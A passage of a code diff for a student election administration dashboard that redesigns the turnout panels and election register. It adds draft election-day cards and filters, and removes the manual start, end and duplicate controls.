-                    <div class="stat-icon" style="background:rgba(139,92,246,.14);color:var(--purple);"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="3" y="3" width="18" height="18" rx="2.5"/><path d="M7.5 12l3 3 6-6.5"/></svg></div>
-                    <div class="stat-number">${active}</div><div class="stat-label">Active Elections</div>
-                </div>
-            </div>
-            <div class="grid-2">
-                <div class="card">
-                    <h2 class="section-title">Turnout by Department</h2>
-                    ${deptRows || '<p class="muted">No students registered.</p>'}
-                </div>
-                <div class="card">
-                    <h2 class="section-title">Overall Turnout</h2>
+                <section class="turnout-panel overview-participation" aria-labelledby="participationTitle">
+                    <div class="turnout-kicker"><h2 id="participationTitle">Distinct participation</h2><strong>${voted} of ${eligibleVoters}</strong></div>
                     <div class="donut-wrap">
                         ${donut}
                         <div class="donut-legend">
-                            <div class="lg-item"><span class="dot" style="background:#84cc16;"></span> Voted — ${voted}</div>
-                            <div class="lg-item"><span class="dot" style="background:var(--line-strong);"></span> Not voted — ${notVoted}</div>
+                            <div class="lg-item"><span class="dot" style="background:var(--brand-green-accent);"></span>Ballot submitted — ${voted}</div>
+                            <div class="lg-item"><span class="dot" style="background:var(--line-strong);"></span>Yet to vote — ${notVoted}</div>
                         </div>
                     </div>
-                    ${sparkline ? `<div style="text-align:center;">${sparkline}<div class="trend-note">${trendDelta === null ? 'Tracking turnout across your checks on this device' : (trendDelta === 0 ? 'No change since your last check' : `<strong>${trendDelta > 0 ? '▲' : '▼'} ${Math.abs(trendDelta)} pt${Math.abs(trendDelta)===1?'':'s'}</strong> since your last check`)} <em>(this device only)</em></div></div>` : ''}
-                    <h3 style="font-size:.95rem;margin:1.5rem 0 .5rem;">Insights</h3>
-                    <ul class="insight-list">
-                        <li>${totalStudents} registered students, ${eligibleVoters} eligible to vote.</li>
-                        <li>${pct}% of eligible voters have voted (${voted} of ${eligibleVoters}).</li>
-                        <li>${active} elections are currently active.</li>
-                        <li>${closed} elections have closed.</li>
-                    </ul>
-                </div>
+                    <div class="participation-footer">
+                        <p class="trend-note">${trendDelta === null ? 'Tracking checks on this device' : (trendDelta === 0 ? 'No change since your last check' : `<strong>${trendDelta > 0 ? '▲' : '▼'} ${Math.abs(trendDelta)} pt${Math.abs(trendDelta)===1?'':'s'}</strong> since your last check`)} <em>(this device only)</em></p>
+                    </div>
+                </section>
             </div>
-            <div class="grid-2" style="margin-top:1.5rem;">
-                <div class="card">
-                    <div class="panel-flex-header">
-                        <h2 class="section-title" style="margin:0;">Recent Activity</h2>
-                        <button class="btn btn-secondary btn-sm" onclick="showPanel('logs')">View All Logs</button>
+            <div class="ops-grid">
+                <section class="ops-panel faculty-panel" aria-labelledby="facultyTurnoutTitle">
+                    <div class="ops-panel-head">
+                        <div><span class="eyebrow">Participation</span><h2 id="facultyTurnoutTitle">Turnout by faculty</h2></div>
                     </div>
-                    ${logsPreview || '<p class="muted">No activity yet.</p>'}
-                </div>
-                <div class="card">
-                    <div class="panel-flex-header">
-                        <h2 class="section-title" style="margin:0;">Recent Elections</h2>
-                        <button class="btn btn-secondary btn-sm" onclick="showPanel('election')">Manage</button>
-                    </div>
-                    ${resultsPreview || '<p class="muted">No elections created yet.</p>'}
+                    <div class="dept-ledger">${deptRows || '<div class="empty-ledger">No eligible students are registered yet.</div>'}</div>
+                </section>
+                <div class="ops-side-stack">
+                    <section class="ops-panel recent-elections" aria-labelledby="recentElectionsTitle">
+                        <div class="ops-panel-head">
+                            <div><span class="eyebrow">Contests</span><h2 id="recentElectionsTitle">Recent elections</h2></div>
+                        </div>
+                        <div class="board-list">${recentElections || '<div class="empty-ledger">No elections are on the register yet.</div>'}</div>
+                    </section>
+                    <section class="ops-panel" aria-labelledby="activityTitle">
+                        <div class="ops-panel-head">
+                            <div><span class="eyebrow">Audit</span><h2 id="activityTitle">Latest activity</h2></div>
+                        </div>
+                        <div class="activity-ledger">${logsPreview || '<div class="empty-ledger">No administrative activity has been recorded yet.</div>'}</div>
+                    </section>
                 </div>
             </div>
         `;
@@ -1422,18 +1413,37 @@ async function renderDashboard(){
 // ELECTION LIST + WIZARD (fully DB-backed)
 // ------------------------------------------------------------------
 let currentElections = [];
-let electionStatusFilter = 'all'; // 'all' | 'ongoing' | 'paused' | 'scheduled' | 'draft' | 'closed'
-let electionSchoolYearFilter = 'all'; // 'all' or a target_school_year_id (string)
-const ELECTION_STATUS_ORDER = ['ongoing', 'paused', 'scheduled', 'draft', 'closed'];
-const ELECTION_STATUS_GROUP_LABEL = {ongoing:'Ongoing', paused:'Paused', scheduled:'Upcoming', draft:'Drafts', closed:'Ended'};
+let electionDayDrafts = [];
+let electionStatusFilter = 'all';
+let electionSchoolYearFilter = 'all';
+const ELECTION_STATUS_ORDER = ['draft', 'ongoing', 'scheduled', 'closed'];
+const ELECTION_STATUS_GROUP_LABEL = {ongoing:'Live now', scheduled:'Upcoming', draft:'Drafts', closed:'Ended'};
 let wizardDraft = null;
 let wizardOriginalSnapshot = null;
+let wizardMode = 'edit';
+let setupEditingKey = null;
+let electionSetupDraft = null;
+let electionSetupOriginalSnapshot = null;
+let electionSetupRequestId = 0;
+let electionDayStarting = false;
+let electionDaySaving = false;
+let electionDetailsCache = {};
+let electionCloneOpen = false;
+let electionCloneMode = 'school-year';
+let electionCloneSourceId = '';
+let electionCloneOptions = {name: false, positions: true, candidates: false};
+let electionCloneApplying = false;
+let electionCloneApplyingDraft = null;
 
 // True once anything in the wizard has actually changed from where it
 // started (a blank draft, or the election as loaded for editing).
 function wizardIsDirty(){
     if (!wizardDraft) return false;
     return JSON.stringify(wizardDraft) !== wizardOriginalSnapshot;
+}
+function electionSetupIsDirty(){
+    if (!electionSetupDraft) return false;
+    return JSON.stringify(electionSetupDraft) !== electionSetupOriginalSnapshot;
 }
 let wizardStep = 1;
 let wizardInvalidFields = new Set(); // field keys currently showing an inline validation error (see goToCandidates)
@@ -1449,7 +1459,13 @@ let departmentOptions = []; // Faculty codes — variable name kept as-is to avo
 let yearOptions = [];
 let schoolYearOptions = []; // [{id, label, start_year, is_active, sort_order}, ...]
 let activeSchoolYear = null; // the one row from schoolYearOptions with is_active true, or null
-let settingsData = { departments: [], year_levels: [], school_years: [] };
+let settingsData = { departments: [], programs: [], year_levels: [], school_years: [] };
+let departmentAddOpen = false;
+let programAddOpen = false;
+let departmentEditKey = null;
+let departmentSaving = new Set();
+let programEditId = null;
+let programSavingId = null;
 
 // ------------------------------------------------------------------
 // ELECTION LOGOS (SSG site-wide logo + per-department DSG logos)
@@ -1477,7 +1493,7 @@ async function loadSettingsData(force = false){
         const res = await fetch(SETTINGS_API);
         settingsData = await res.json();
     } catch (e) {
-        settingsData = { departments: [], year_levels: [], school_years: [], site_settings: {} };
+        settingsData = { departments: [], programs: [], year_levels: [], school_years: [], site_settings: {} };
     }
     departmentOptions = settingsData.departments.map(d => d.code);
     yearOptions = settingsData.year_levels.map(y => y.name);
@@ -1488,17 +1504,9 @@ async function loadSettingsData(force = false){
     settingsData.departments.forEach(d => { departmentLogos[d.code] = d.logo || null; });
 }
 
-// Client-side mirror of currentSchoolYearStartYear() in
-// includes/functions.php — school years run June-May, so before June
-// we're still in the year that started last calendar year.
+// Client-side mirror of currentSchoolYearStartYear() in includes/functions.php.
 function currentSchoolYearStartYearClient(){
-    const now = new Date();
-    const y = now.getFullYear();
-    const m = now.getMonth() + 1; // JS months are 0-11
-    return m >= 6 ? y : y - 1;
-}
-function nextSchoolYearStartYearClient(){
-    return currentSchoolYearStartYearClient() + 1;
+    return new Date().getFullYear();
 }
 
 // Client-side mirror of computeYearLevel() in includes/functions.php —
@@ -1519,205 +1527,187 @@ async function loadElectionList(){
         ${'<div class="skeleton skel-card"></div>'.repeat(2)}
     `;
     try {
-        const res = await fetch(ELECTIONS_API);
-        currentElections = await res.json();
+        const [electionsResponse, draftsResponse] = await Promise.all([
+            fetch(ELECTIONS_API),
+            fetch(`${ELECTIONS_API}?drafts=1`)
+        ]);
+        const [elections, drafts] = await Promise.all([electionsResponse.json(), draftsResponse.json()]);
+        if (!electionsResponse.ok || !draftsResponse.ok || !Array.isArray(elections) || !Array.isArray(drafts)) {
+            throw new Error('Election register response was invalid.');
+        }
+        currentElections = elections;
+        electionDayDrafts = drafts;
         renderElectionList();
     } catch (e) {
         document.getElementById('panel-election').innerHTML = '<div class="alert alert-error">Failed to load elections.</div>';
     }
 }
 
-const ELECTION_STATUS_DOT_COLOR = {ongoing:'#22c55e', paused:'#f59e0b', scheduled:'#6366f1', draft:'#94a3b8', closed:'#ef4444'};
+const ELECTION_STATUS_DOT_COLOR = {ongoing:'var(--success)', scheduled:'var(--accent)', draft:'var(--muted)', closed:'var(--danger)'};
 
 function renderElectionCard(e){
+    const lifecycle = electionStatusGroup(e.status);
     const now = new Date();
-    const start = new Date(e.start_date);
     const end = new Date(e.end_date);
-    let remaining = '';
-    if (e.status === 'ongoing') {
-        const diff = end - now;
-        if (diff > 0) {
-            const h = Math.floor(diff/3600000), m = Math.floor((diff%3600000)/60000), s = Math.floor((diff%60000)/1000);
-            remaining = `${String(h).padStart(2,'0')}:${String(m).padStart(2,'0')}:${String(s).padStart(2,'0')}`;
-        } else { remaining = '00:00:00'; }
-    }
-    // Starting/ending now happen automatically based on the saved
-    // schedule (see syncElectionStatuses() on the server), so the
-    // schedule is only locked once the election has actually begun.
-    const schedEditable = e.status !== 'ongoing' && e.status !== 'closed';
-    const isClosed = e.status === 'closed';
-    const isPaused = e.status === 'paused';
-    const isDraft = e.status === 'draft';
-    const canStartNow = e.status === 'scheduled';
-
     let remainingHtml;
-    if (e.status === 'ongoing') {
-        remainingHtml = `<div class="remaining-time"><strong>Ends in:</strong> <span>${remaining}</span></div>`;
-    } else if (isClosed) {
-        remainingHtml = `<div class="remaining-time">This election has ended.</div>`;
-    } else if (isPaused) {
-        remainingHtml = `<div class="remaining-time">Paused — voting is on hold.</div>`;
-    } else if (isDraft) {
-        remainingHtml = `<div class="remaining-time">Hidden from students — save a schedule to activate</div>`;
+    if (lifecycle === 'ongoing') {
+        const diff = Math.max(end - now, 0);
+        const h = Math.floor(diff/3600000), m = Math.floor((diff%3600000)/60000), s = Math.floor((diff%60000)/1000);
+        remainingHtml = `<div class="remaining-time"><strong>Voting closes in</strong><span>${String(h).padStart(2,'0')}:${String(m).padStart(2,'0')}:${String(s).padStart(2,'0')}</span></div>`;
+    } else if (lifecycle === 'closed') {
+        remainingHtml = '<div class="remaining-time">Voting has ended.</div>';
+    } else if (lifecycle === 'draft') {
+        remainingHtml = '<div class="remaining-time">Draft ballot · ready to add to an election day</div>';
     } else {
-        remainingHtml = `<div class="remaining-time">Starts automatically on ${fmtDateTime(e.start_date)}</div>`;
+        remainingHtml = `<div class="remaining-time">Scheduled for ${fmtDateOnly(e.start_date)}</div>`;
     }
 
-    // Primary (lifecycle) actions on the left, Edit/Delete/Archive grouped
-    // and pushed to the right via margin-left:auto — keeps the destructive/
-    // structural actions visually separate from the day-to-day ones.
-    const primaryActions = `
-        ${canStartNow ? `<button class="btn btn-primary" onclick="startElection(${e.id})">Start Now</button>` : ''}
-        ${isPaused ? `<button class="btn btn-primary" onclick="startElection(${e.id})">Resume</button>` : ''}
-        ${(e.status === 'ongoing' || isPaused) ? `<button class="btn btn-danger" onclick="endElection(${e.id})">End Now</button>` : ''}
-        <button class="btn btn-secondary" onclick="viewElectionResults(${e.id})">View Live Results</button>
+    const canEdit = lifecycle !== 'ongoing' && lifecycle !== 'closed' && e.status !== 'paused';
+    const canDelete = lifecycle !== 'ongoing' && lifecycle !== 'closed' && e.status !== 'paused';
+    const primaryActions = `<button class="btn btn-secondary btn-sm" onclick="viewElectionResults(${e.id})">View results</button>`;
+    const secondaryActions = `
+        ${canEdit ? `<button class="btn btn-secondary btn-sm" onclick="editElection(${e.id})">${lifecycle === 'draft' ? 'Edit draft' : 'Edit details'}</button>` : ''}
+        ${lifecycle === 'draft' ? `<button class="btn btn-secondary btn-sm" onclick="addDraftToSetup(${e.id})">Add to election day</button>` : ''}
+        ${canDelete ? `<button class="btn btn-danger btn-sm" onclick="deleteElection(${e.id})">Delete</button>` : ''}
     `;
-    const secondaryActions = isClosed
-        ? `<button class="btn btn-primary" onclick="archiveElection(${e.id})">Archive</button><button class="btn btn-secondary" onclick="duplicateElection(${e.id})" title="Copy this election into a new draft">Duplicate</button>`
-        : `
-            ${e.status !== 'ongoing' ? `<button class="btn btn-secondary" onclick="editElection(${e.id})">Edit</button>` : ''}
-            <button class="btn btn-secondary" onclick="duplicateElection(${e.id})" title="Copy this election into a new draft">Duplicate</button>
-            ${e.status !== 'ongoing' ? `<button class="btn btn-danger" onclick="deleteElection(${e.id})">Delete</button>` : ''}
-        `;
 
     return `
-    <div class="election-card status-${e.status}">
-        <div class="card-top-row">
-            <span class="status-large ${statusClass(e.status)}"><span class="status-dot"></span>${statusLabel(e.status)}</span>
-            ${syBadgeHtml(e.target_school_year_label)}
+    <article class="election-card election-record status-${lifecycle}">
+        <div class="record-main">
+            <div class="record-identity">
+                <div class="election-logo-badge">${electionLogoHtml(e.type, e.department)}</div>
+                <div>
+                    <h2 class="election-title">${escapeHtml(e.name)}</h2>
+                    <div class="election-sub">${e.type === 'SSG' ? 'Supreme Student Government' : 'Faculty election — ' + escapeHtml(e.department || '')}</div>
+                </div>
+            </div>
             ${remainingHtml}
         </div>
-        <div style="display:flex;align-items:flex-start;gap:.85rem;">
-            <div class="election-logo-badge">${electionLogoHtml(e.type, e.department)}</div>
-            <div>
-                <h2 class="election-title">${escapeHtml(e.name)}</h2>
-                <div class="election-sub">${e.type === 'SSG' ? 'Supreme Student Government' : 'Department Student Government — ' + escapeHtml(e.department || '')}</div>
+        <div class="record-schedule schedule-box">
+            <div class="schedule-field schedule-field-date"><span class="schedule-field-label">Election day</span><strong>${fmtDateOnly(e.start_date)}</strong></div>
+            <div class="schedule-field schedule-field-status">
+                <span class="schedule-field-label">Status</span>
+                <strong class="schedule-value status-large ${statusClass(lifecycle)}"><span class="status-dot"></span>${statusLabel(lifecycle)}</strong>
+                ${e.has_tie ? '<span class="status-tie">Tie</span>' : ''}
             </div>
+            <div class="schedule-field schedule-field-year"><span class="schedule-field-label">School year</span><strong class="schedule-value schedule-year-value">${escapeHtml(e.target_school_year_label || '—')}</strong></div>
         </div>
-        <div class="schedule-box">
-            <div class="schedule-field">
-                <label>Start</label>
-                <input type="datetime-local" id="start_${e.id}" value="${e.start_date.replace(' ', 'T')}" ${schedEditable ? '' : 'disabled'}>
-            </div>
-            <div class="schedule-field">
-                <label>End</label>
-                <input type="datetime-local" id="end_${e.id}" value="${e.end_date.replace(' ', 'T')}" ${schedEditable ? '' : 'disabled'}>
-            </div>
-            ${schedEditable ? `<button class="btn btn-secondary" onclick="saveSchedule(${e.id})">${isDraft ? 'Save Schedule (activates it)' : 'Save Schedule'}</button>` : ''}
-        </div>
-        <div class="card-actions">
+        <div class="record-actions card-actions">
             <div class="action-group-primary">${primaryActions}</div>
             <div class="action-group-secondary">${secondaryActions}</div>
         </div>
-    </div>`;
+    </article>`;
+}
+
+function renderElectionDayDraftCard(draft){
+    const state = draft.state || {};
+    const selectedKeys = Array.isArray(state.selectedOrganizations) ? state.selectedOrganizations : [];
+    const organizations = new Map(setupOrganizations().map(organization => [organization.key, organization]));
+    const included = selectedKeys.map(key => organizations.get(key)?.label || (String(key).startsWith('DSG:') ? `${String(key).slice(4)} (DSG)` : String(key)));
+    const ready = selectedKeys.filter(key => electionBallotIsReady(state.elections?.[key])).length;
+    const dateLabel = state.startDate ? fmtDateOnly(state.startDate) : 'Date not set';
+    return `
+        <article class="election-card election-record election-day-draft-card status-draft">
+            <div class="record-main">
+                <div class="record-identity"><div><span class="status-pill status-draft">Draft</span><h2 class="election-title">${escapeHtml(draft.title || 'Untitled election day')}</h2><div class="election-sub">${escapeHtml(draft.target_school_year_label || 'School year not set')}</div></div></div>
+            </div>
+            <div class="record-schedule schedule-box">
+                <div class="schedule-field schedule-field-date"><span class="schedule-field-label">Planned date</span><strong>${escapeHtml(dateLabel)}</strong></div>
+                <div class="schedule-field schedule-field-status"><span class="schedule-field-label">School year</span><strong class="schedule-value schedule-year-value">${escapeHtml(draft.target_school_year_label || '—')}</strong></div>
+                <div class="schedule-field schedule-field-year"><span class="schedule-field-label">Readiness</span><strong class="schedule-value schedule-year-value">${ready} of ${selectedKeys.length} selected ready</strong></div>
+            </div>
+            <div class="draft-card-organizations"><span class="schedule-field-label">Included organizations</span><div class="draft-organization-list">${included.length ? included.map(label => `<span class="sy-badge">${escapeHtml(label)}</span>`).join('') : '<span class="election-sub">No organizations selected</span>'}</div></div>
+            <div class="record-actions card-actions"><div class="action-group-primary"><button class="btn btn-primary btn-sm" onclick="openElectionDayDraft(${Number(draft.id)})">Continue setup</button></div><div class="action-group-secondary"><button class="btn btn-danger btn-sm" onclick="deleteElectionDayDraft(${Number(draft.id)})">Delete</button></div></div>
+        </article>`;
+}
+
+function electionSchoolYearOptions(){
+    const counts = {};
+    currentElections.forEach(e => {
+        const key = e.target_school_year_id || 'none';
+        counts[key] = (counts[key] || 0) + 1;
+    });
+    electionDayDrafts.forEach(draft => {
+        const key = draft.target_school_year_id || 'none';
+        counts[key] = (counts[key] || 0) + 1;
+    });
+    const years = schoolYearOptions.length ? schoolYearOptions : (activeSchoolYear ? [activeSchoolYear] : []);
+    return `<option value="all">All school years</option>` + years.map(sy =>
+        `<option value="${sy.id}" ${String(electionSchoolYearFilter) === String(sy.id) ? 'selected' : ''}>${escapeHtml(sy.label)} · ${counts[sy.id] || 0}</option>`
+    ).join('');
 }
 
 function renderElectionList(){
     const container = document.getElementById('panel-election');
-    const visibleElections = currentElections.filter(e => e.status !== 'archived');
+    const years = schoolYearOptions.length ? schoolYearOptions : (activeSchoolYear ? [activeSchoolYear] : []);
+    const validYear = electionSchoolYearFilter === 'all' || years.some(sy => String(sy.id) === String(electionSchoolYearFilter));
+    if (!validYear) electionSchoolYearFilter = 'all';
 
-    let listHtml = '';
-    let wizardHtml = '<div id="electionWizardView" style="display:none;"></div>';
+    const syFilteredElections = electionSchoolYearFilter === 'all'
+        ? currentElections
+        : currentElections.filter(e => String(e.target_school_year_id) === String(electionSchoolYearFilter));
+    const syFilteredDrafts = electionSchoolYearFilter === 'all'
+        ? electionDayDrafts
+        : electionDayDrafts.filter(draft => String(draft.target_school_year_id) === String(electionSchoolYearFilter));
+    const statusCounts = {};
+    syFilteredElections.forEach(e => {
+        const group = electionStatusGroup(e.status);
+        statusCounts[group] = (statusCounts[group] || 0) + 1;
+    });
+    if (syFilteredDrafts.length) statusCounts.draft = (statusCounts.draft || 0) + syFilteredDrafts.length;
+    if (electionStatusFilter !== 'all' && !statusCounts[electionStatusFilter]) electionStatusFilter = 'all';
+    const filteredElections = electionStatusFilter === 'all'
+        ? syFilteredElections
+        : syFilteredElections.filter(e => electionStatusGroup(e.status) === electionStatusFilter);
+    const filteredDrafts = electionStatusFilter === 'all' || electionStatusFilter === 'draft' ? syFilteredDrafts : [];
+    const visibleCount = filteredElections.length + filteredDrafts.length;
 
-    if (!visibleElections.length) {
-        listHtml = `
-            <div id="electionListView">
-                <div class="panel-flex-header">
-                    <h2 class="section-title" style="margin:0;">Elections</h2>
-                    <div style="display:flex;gap:.6rem;flex-wrap:wrap;">
-                        <button class="btn btn-secondary" onclick="openNextSchoolYearModal()">Archive All &amp; Start New Cycle</button>
-                        <button class="btn btn-primary" onclick="openCreateElection()">+ Create New Election</button>
-                    </div>
-                </div>
-                <div class="coming-soon">No elections yet. Create one to get started.</div>
-            </div>
-        `;
-    } else {
-        // Election School Year filter — narrows to one target school year
-        // before the status grouping below, since elections are usually
-        // created a year ahead and it's easy to lose track of which batch
-        // is for which year once a few pile up.
-        const syCounts = {};
-        visibleElections.forEach(e => {
-            const key = e.target_school_year_id || 'none';
-            syCounts[key] = (syCounts[key] || 0) + 1;
-        });
-        const syKnown = [...new Set(visibleElections.map(e => e.target_school_year_id).filter(Boolean))]
-            .map(id => schoolYearOptions.find(sy => sy.id === id))
-            .filter(Boolean)
-            .sort((a,b) => b.start_year - a.start_year);
-        if (electionSchoolYearFilter !== 'all' && !syCounts[electionSchoolYearFilter]) electionSchoolYearFilter = 'all';
+    const registerHeader = `
+        <div class="register-heading">
+            <div><h2>Election register</h2><p>Review every school year, follow the four lifecycle stages, and start a shared election day for one or more organizations.</p></div>
+            <div class="register-actions"><button class="btn btn-primary" onclick="openCreateElection()">New election</button></div>
+        </div>`;
+    const schoolYearFilter = years.length ? `
+        <div class="register-tools">
+            <div class="register-tools-summary"><span class="eyebrow">Filter the register</span><span>${visibleCount} of ${currentElections.length + electionDayDrafts.length} records in view</span></div>
+            <label class="field-inline" for="electionSchoolYearFilter"><span>School year</span><select id="electionSchoolYearFilter" onchange="electionSchoolYearFilter=this.value; renderElectionList();">${electionSchoolYearOptions()}</select></label>
+        </div>` : '';
+    const filterPills = ['all', ...ELECTION_STATUS_ORDER.filter(s => statusCounts[s])].map(s => {
+        const isAll = s === 'all';
+        const selected = electionStatusFilter === s;
+        const label = isAll ? 'All records' : ELECTION_STATUS_GROUP_LABEL[s];
+        const count = isAll ? syFilteredElections.length + syFilteredDrafts.length : statusCounts[s];
+        return `<button type="button" class="register-filter ${selected ? 'selected' : ''}" aria-pressed="${selected}" onclick="electionStatusFilter='${s}'; renderElectionList();">${isAll ? '' : `<span class="dot" style="background:${ELECTION_STATUS_DOT_COLOR[s]};"></span>`}${label}<span class="fbadge">${count}</span></button>`;
+    }).join('');
 
-        const syFilterBar = syKnown.length > 1 ? `
-            <div class="form-row" style="max-width:260px;margin-bottom:1rem;">
-                <label>Election School Year</label>
-                <select onchange="electionSchoolYearFilter=this.value; renderElectionList();">
-                    <option value="all">All (${visibleElections.length})</option>
-                    ${syKnown.map(sy => `<option value="${sy.id}" ${String(electionSchoolYearFilter)===String(sy.id)?'selected':''}>${escapeHtml(sy.label)} (${syCounts[sy.id]||0})</option>`).join('')}
-                </select>
-            </div>` : '';
+    let groupsHtml = '';
+    ELECTION_STATUS_ORDER.forEach((status, groupIndex) => {
+        const group = filteredElections.filter(e => electionStatusGroup(e.status) === status);
+        const groupedDrafts = status === 'draft' ? filteredDrafts : [];
+        const groupCount = group.length + groupedDrafts.length;
+        if (!groupCount) return;
+        groupsHtml += `
+            <section class="register-group" aria-labelledby="register-status-${status}">
+                <header class="register-group-heading"><div class="register-group-title"><span class="register-group-number">0${groupIndex + 1}</span><h3 id="register-status-${status}">${ELECTION_STATUS_GROUP_LABEL[status]}</h3></div><span>${groupCount} ${groupCount === 1 ? 'election' : 'elections'}</span></header>
+                <div class="election-cards">${groupedDrafts.map(renderElectionDayDraftCard).join('')}${group.map(renderElectionCard).join('')}</div>
+            </section>`;
+    });
 
-        const syFilteredElections = electionSchoolYearFilter === 'all'
-            ? visibleElections
-            : visibleElections.filter(e => String(e.target_school_year_id) === String(electionSchoolYearFilter));
-
-        // Group elections by status (Ongoing → Paused → Upcoming → Drafts →
-        // Ended) instead of leaving them in raw API order, where a mixed
-        // batch of statuses reads as random clutter. A filter bar lets the
-        // admin narrow to just one status when the list gets long.
-        const statusCounts = {};
-        syFilteredElections.forEach(e => { statusCounts[e.status] = (statusCounts[e.status] || 0) + 1; });
-        if (electionStatusFilter !== 'all' && !statusCounts[electionStatusFilter]) electionStatusFilter = 'all';
-
-        const filterPills = ['all', ...ELECTION_STATUS_ORDER.filter(s => statusCounts[s])].map(s => {
-            const isAll = s === 'all';
-            const selected = electionStatusFilter === s;
-            const label = isAll ? 'All' : ELECTION_STATUS_GROUP_LABEL[s];
-            const count = isAll ? syFilteredElections.length : statusCounts[s];
-            return `<button class="${selected ? 'selected' : ''}" onclick="electionStatusFilter='${s}'; renderElectionList();">${isAll ? '' : `<span class="dot" style="background:${ELECTION_STATUS_DOT_COLOR[s]};"></span>`}${label}<span class="fbadge">${count}</span></button>`;
-        }).join('');
-
-        const filteredElections = electionStatusFilter === 'all' ? syFilteredElections : syFilteredElections.filter(e => e.status === electionStatusFilter);
-
-        let groupsHtml = '';
-        ELECTION_STATUS_ORDER.forEach(status => {
-            const group = filteredElections.filter(e => e.status === status);
-            if (!group.length) return;
-            groupsHtml += `
-                <div class="election-group-header">
-                    <span class="dot ${status}"></span>
-                    <span class="label">${ELECTION_STATUS_GROUP_LABEL[status]}</span>
-                    <span class="count">${group.length}</span>
-                </div>
-                <div class="election-cards">${group.map(renderElectionCard).join('')}</div>
-            `;
-        });
-
-        listHtml = `
-            <div id="electionListView">
-                <div class="panel-flex-header">
-                    <h2 class="section-title" style="margin:0;">Elections</h2>
-                    <div style="display:flex;gap:.6rem;flex-wrap:wrap;">
-                        <button class="btn btn-secondary" onclick="openNextSchoolYearModal()">Archive All &amp; Start New Cycle</button>
-                        <button class="btn btn-primary" onclick="openCreateElection()">+ Create New Election</button>
-                    </div>
-                </div>
-                ${syFilterBar}
-                ${Object.keys(statusCounts).length > 1 ? `<div class="election-filter-bar">${filterPills}</div>` : ''}
-                ${groupsHtml}
-            </div>
-        `;
-    }
-
-    container.innerHTML = listHtml + wizardHtml;
+    const emptyHtml = visibleCount ? '' : `
+        <div class="empty-state"><span class="empty-code">00</span><h3>No elections in this view</h3><p>Choose another school year or use New election to start an election day.</p></div>`;
+    container.innerHTML = `
+        <div id="electionListView">
+            ${registerHeader}
+            ${schoolYearFilter}
+            <div class="register-filter-wrap"><span class="register-filter-label">Status</span><div class="register-filters">${filterPills}</div></div>
+            ${groupsHtml}
+            ${emptyHtml}
+        </div>
+        <div id="electionSetupView" style="display:none;"></div>
+        <div id="electionWizardView" style="display:none;"></div>`;
 }
 
-// ------------------------------------------------------------------
-// ELECTION LIFECYCLE ACTIONS (Start/Pause/End/Delete/Save Schedule/
-// View Results) — these send lightweight PATCH-style PUT requests
-// (no "positions" key in the body) so the API only touches the field
-// that changed instead of requiring the full position/candidate roster.
-// ------------------------------------------------------------------
+// Lightweight election updates are limited to results visibility.
 async function electionPatch(id, extra){
     try {
         const res = await fetch(ELECTIONS_API, {
@@ -1731,53 +1721,8 @@ async function electionPatch(id, extra){
     } catch (e) { showToast('Network error. Please try again.', 'error'); return false; }
 }
 
-async function saveSchedule(id){
-    const startEl = document.getElementById('start_' + id);
-    const endEl = document.getElementById('end_' + id);
-    const start = startEl.value;
-    const end = endEl.value;
-    if (!start || !end) { showToast('Please set both a start and end date/time.', 'warning'); return; }
-    if (new Date(end) <= new Date(start)) { showToast('End time must be after the start time.', 'warning'); return; }
-    const e = currentElections.find(e => e.id === id);
-    const ok = await electionPatch(id, {start, end});
-    if (!ok) return;
-    addLog(`Updated schedule for "${e ? e.name : 'election'}" (${fmtDateTime(start)} → ${fmtDateTime(end)})`);
-    showToast('Schedule saved.', 'success');
-    await loadElectionList();
-}
-
-async function startElection(id){
-    const e = currentElections.find(e => e.id === id);
-    const ok = await electionPatch(id, {status: 'ongoing'});
-    if (!ok) return;
-    addLog(`Started election: ${e ? e.name : id}`);
-    showToast(`"${e ? e.name : 'Election'}" is now open for voting.`, 'success');
-    await loadElectionList();
-}
-async function pauseElection(id){
-    const e = currentElections.find(e => e.id === id);
-    const ok = await electionPatch(id, {status: 'paused'});
-    if (!ok) return;
-    addLog(`Paused election: ${e ? e.name : id}`);
-    showToast(`"${e ? e.name : 'Election'}" paused.`, 'info');
-    await loadElectionList();
-}
-async function endElection(id){
-    const e = currentElections.find(e => e.id === id);
-    const confirmed = await showConfirmModal({
-        title: 'End this election now?',
-        message: `Voting for "${e ? e.name : 'this election'}" will be closed immediately, before its scheduled end time.`,
-        confirmLabel: 'End Election',
-    });
-    if (!confirmed) return;
-    const ok = await electionPatch(id, {status: 'closed'});
-    if (!ok) return;
-    addLog(`Ended election: ${e ? e.name : id}`);
-    showToast(`"${e ? e.name : 'Election'}" has been ended.`, 'success');
-    await loadElectionList();
-}
 async function setElectionVisibility(id, visibility){
-    const e = currentElections.find(e => e.id === id);
+    const e = currentElections.find(e => String(e.id) === String(id));
     const ok = await electionPatch(id, {results_visibility: visibility});
     if (!ok) return;
     addLog(`Set results visibility for "${e ? e.name : id}" to "${visibility}"`);
@@ -1786,35 +1731,8 @@ async function setElectionVisibility(id, visibility){
     if (document.getElementById('panel-results').classList.contains('active')) renderResults();
 }
 
-// Duplicates an election into a brand-new DRAFT copy (Batch C1): the
-// copy gets fresh position/candidate rows and NO votes, so it is a
-// clean slate for the next cycle with the same roster. Photos survive
-// the copy (data URLs are re-validated, legacy assets/ paths pass
-// through saveCandidatePhoto unchanged).
-async function duplicateElection(id){
-    const e = currentElections.find(e => e.id === id);
-    const confirmed = await showConfirmModal({
-        title: 'Duplicate this election?',
-        message: `"${e ? e.name : 'This election'}" will be copied as a new DRAFT election with the same positions and candidates but no votes. You can then rename and schedule the copy.`,
-        confirmLabel: 'Create Copy',
-        danger: false,
-    });
-    if (!confirmed) return;
-    try {
-        const res = await fetch(ELECTIONS_API, {
-            method: 'POST',
-            headers: {'Content-Type': 'application/json'},
-            body: JSON.stringify({csrf_token: CSRF_TOKEN, duplicateOf: id})
-        });
-        const data = await res.json();
-        if (!res.ok || data.error) { showToast(data.error || 'Duplicate failed.', 'error'); return; }
-        addLog(`Duplicated election: ${e ? e.name : id}`);
-        showToast(`Draft copy created${data.id ? ' (election #' + data.id + ')' : ''}.`, 'success');
-        await loadElectionList();
-    } catch (err) { showToast('Network error. Please try again.', 'error'); }
-}
 async function deleteElection(id){
-    const e = currentElections.find(e => e.id === id);
+    const e = currentElections.find(e => String(e.id) === String(id));
     const confirmed = await showConfirmModal({
         title: 'Delete this election?',
